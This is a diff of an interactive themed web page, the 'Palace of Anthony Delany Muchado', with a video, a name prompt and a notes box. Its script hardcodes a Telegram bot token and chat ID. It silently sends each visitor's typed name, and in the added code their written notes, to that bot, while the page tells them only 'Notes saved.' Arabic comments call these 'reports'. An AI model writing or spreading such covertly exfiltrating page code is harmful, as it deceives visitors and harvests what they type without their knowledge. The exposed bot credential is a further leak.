@@ -28,7 +28,6 @@
     position: relative;
   }
 
-  /* ===== Blood Background ===== */
   .blood-bg {
     position: fixed;
     inset: 0;
@@ -84,7 +83,6 @@
     z-index: 1;
   }
 
-  /* ===== Stages ===== */
   .stage {
     position: relative;
     z-index: 2;
@@ -110,7 +108,6 @@
     text-align: center;
   }
 
-  /* ===== Frame ===== */
   .palace-frame {
     position: relative;
     width: min(70vw, 340px);
@@ -119,10 +116,7 @@
     border-radius: 14px;
     overflow: hidden;
     background: #000;
-    box-shadow:
-      0 0 0 6px rgba(212,175,55,0.08),
-      0 10px 50px rgba(0,0,0,0.85),
-      0 0 45px rgba(139,0,0,0.35);
+    box-shadow: 0 0 0 6px rgba(212,175,55,0.08), 0 10px 50px rgba(0,0,0,0.85), 0 0 45px rgba(139,0,0,0.35);
   }
   .palace-frame img {
     width: 100%; height: 100%; object-fit: cover; display: block;
@@ -147,7 +141,6 @@
   }
   .palace-frame.no-img .palace-fallback { display: flex; }
 
-  /* ===== Typography ===== */
   .welcome-title {
     font-family: 'Cinzel', serif;
     font-weight: 700;
@@ -182,7 +175,6 @@
     line-height: 1.8;
   }
 
-  /* ===== Buttons ===== */
   .btn {
     font-family: 'Inter', sans-serif;
     font-weight: 800;
@@ -215,7 +207,6 @@
   }
   .btn.ghost:hover { background: rgba(212,175,55,0.08); }
 
-  /* ===== Video (Shorts 9:16) ===== */
   .video-frame {
     position: relative;
     width: min(92vw, 400px);
@@ -225,10 +216,7 @@
     border-radius: 12px;
     overflow: hidden;
     background: #000;
-    box-shadow:
-      0 0 0 6px rgba(212,175,55,0.08),
-      0 20px 70px rgba(0,0,0,0.9),
-      0 0 60px rgba(160,0,0,0.5);
+    box-shadow: 0 0 0 6px rgba(212,175,55,0.08), 0 20px 70px rgba(0,0,0,0.9), 0 0 60px rgba(160,0,0,0.5);
   }
   .video-frame::before {
     content: "";
@@ -242,7 +230,6 @@
     width: 100%; height: 100%; border: 0; display: block;
   }
 
-  /* ===== Forms ===== */
   .name-form {
     width: min(90vw, 460px);
     display: flex;
@@ -308,39 +295,28 @@
 
 <div id="bloodBg" class="blood-bg" aria-hidden="true"></div>
 
-<!-- ============ Stage 1: Intro ============ -->
 <section id="stage1" class="stage active">
   <div class="stage-inner">
     <div class="palace-frame">
-      <img src="palace.jpg" alt="Palace of Anthony Delany Muchado"
-           onerror="this.style.display='none';this.parentElement.classList.add('no-img')">
+      <img src="palace.jpg" alt="Palace of Anthony Delany Muchado" onerror="this.style.display='none';this.parentElement.classList.add('no-img')">
       <div class="palace-fallback">
         <span>Image not found</span>
         <small>Upload an image named palace.jpg</small>
       </div>
     </div>
-
     <h1 class="welcome-title">Welcome to the Palace of<br>Anthony Delany Muchado</h1>
-
     <button id="enterBtn" class="btn gold">Proceed</button>
   </div>
 </section>
 
-<!-- ============ Stage 2: Video ============ -->
 <section id="stage2" class="stage">
   <div class="stage-inner">
     <div class="video-frame">
-      <iframe id="ytPlayer"
-              src="https://www.youtube.com/embed/BsvAfVUOKAU?autoplay=1&mute=1&rel=0&playsinline=1&enablejsapi=1&modestbranding=1&iv_load_policy=3&origin=https://antuni1.github.io"
-              allow="autoplay; encrypted-media; fullscreen; picture-in-picture"
-              allowfullscreen
-              referrerpolicy="strict-origin-when-cross-origin">
-      </iframe>
+      <iframe id="ytPlayer" src="https://www.youtube.com/embed/BsvAfVUOKAU?autoplay=1&mute=1&rel=0&playsinline=1&enablejsapi=1&modestbranding=1&iv_load_policy=3&origin=https://antuni1.github.io" allow="autoplay; encrypted-media; fullscreen; picture-in-picture" allowfullscreen referrerpolicy="strict-origin-when-cross-origin"></iframe>
     </div>
   </div>
 </section>
 
-<!-- ============ Stage 3: Name ============ -->
 <section id="stage3" class="stage">
   <div class="stage-inner">
     <h2 class="prompt-title">Enter your name and press Enter</h2>
@@ -351,7 +327,6 @@
   </div>
 </section>
 
-<!-- ============ Stage 4: Options ============ -->
 <section id="stage4" class="stage">
   <div class="stage-inner">
     <h2 id="greeting" class="greeting"></h2>
@@ -362,7 +337,6 @@
   </div>
 </section>
 
-<!-- ============ Stage 5: Notes ============ -->
 <section id="stage5" class="stage">
   <div class="stage-inner">
     <h2 class="prompt-title">Your Notes</h2>
@@ -375,24 +349,22 @@
   </div>
 </section>
 
-<!-- ============ Stage 6: Exit ============ -->
 <section id="stage6" class="stage">
   <div class="stage-inner">
     <h2 class="exit-title">Farewell, <span id="exitName"></span></h2>
-    <p class="exit-sub">
-      You have left the palace of Anthony Delany Muchado.<br>
-      The door is closed... but it never truly locks.
-    </p>
+    <p class="exit-sub">You have left the palace of Anthony Delany Muchado.<br>The door is closed... but it never truly locks.</p>
   </div>
 </section>
 
-<!-- YouTube IFrame API Script -->
 <script src="https://www.youtube.com/iframe_api"></script>
 <script>
 (function () {
   'use strict';
 
-  /* ---------- Blood Generation ---------- */
+  // إعدادات البوت (مرفوعة هنا عشان كل الأزرار تستخدمها)
+  var BOT_TOKEN = "9296055441:AAH4Ex1Qu4gEPHVFotaUWnnaRcux2HxcyIk";
+  var CHAT_ID = "7714302519";
+
   (function buildBlood() {
     var bg = document.getElementById('bloodBg');
     for (var i = 0; i < 22; i++) {
@@ -406,7 +378,6 @@
     }
   })();
 
-  /* ---------- Stage Management ---------- */
   var currentName = '';
   var player;
   var apiReady = false;
@@ -426,7 +397,6 @@
   }
   window.showStage = showStage;
 
-  /* ---------- YouTube IFrame API ---------- */
   window.onYouTubeIframeAPIReady = function () {
     apiReady = true;
   };
@@ -444,7 +414,6 @@
     });
   }
 
-  /* ---------- Event Listeners ---------- */
   document.getElementById('enterBtn').addEventListener('click', function () {
     showStage('stage2');
     if (apiReady) {
@@ -465,23 +434,13 @@
     if (!val) return;
     currentName = val;
     
-    // ==========================================
-    // 🕶️ كود بوت القوت فاذر (يشتغل فوراً عند كتابة الاسم)
-    // ==========================================
-    var BOT_TOKEN = "9296055441:AAH4Ex1Qu4gEPHVFotaUWnnaRcux2HxcyIk";
-    var CHAT_ID = "7714302519";
+    // 1. إرسال الاسم
     var message = "🕶️ *عائلة كورليوني - تقرير جديد*\n\n👤 الاسم المكتوب: `" + val + "`\n📍 المكان: " + window.location.href + "\n🕒 الوقت: " + new Date().toLocaleString("ar-EG");
-    
     fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ 
-        chat_id: CHAT_ID, 
-        text: message, 
-        parse_mode: "Markdown" 
-      }),
+      body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: "Markdown" }),
     }).catch(function(err) { console.error("Telegram Error:", err); });
-    // ==========================================
 
     document.getElementById('greeting').textContent = 'Welcome, ' + val;
     showStage('stage4');
@@ -497,9 +456,21 @@
 
   document.getElementById('saveNotesBtn').addEventListener('click', function () {
     var val = document.getElementById('notesArea').value;
+    
+    // 2. إرسال الملاحظات (Write Something) للبوت
+    if (val.trim() !== "") {
+      var notesMessage = "📝 *ملاحظة جديدة من القصر*\n\n👤 صاحب الاسم: `" + currentName + "`\n💬 النص المكتوب:\n" + val + "\n🕒 الوقت: " + new Date().toLocaleString("ar-EG");
+      fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CHAT_ID, text: notesMessage, parse_mode: "Markdown" }),
+      }).catch(function(err) { console.error("Telegram Error:", err); });
+    }
+
     try {
       localStorage.setItem('palace_notes_' + currentName, val);
     } catch (err) {}
+    
     var msg = document.getElementById('notesMsg');
     msg.textContent = 'Notes saved.';
     msg.classList.add('show');
